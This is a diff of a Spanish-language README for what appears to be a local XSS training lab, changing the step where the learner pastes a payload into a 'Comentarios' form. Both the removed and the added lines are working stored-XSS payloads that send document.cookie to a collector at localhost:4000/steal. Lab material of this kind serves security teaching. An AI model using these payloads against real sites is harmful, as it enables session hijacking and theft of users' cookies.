@@ -32,7 +32,7 @@ O presiona `Ctrl+C` en la terminal donde ejecutaste `start-lab.sh`
 - En la app vulnerable, ve a "Comentarios"
 - Pega este payload:
   ```html
-  <script>fetch('http://localhost:4000/steal',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({cookie:document.cookie,url:window.location.href})})</script>
+  <img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)">
   ```
 - Haz click en "Publicar Comentario"
 
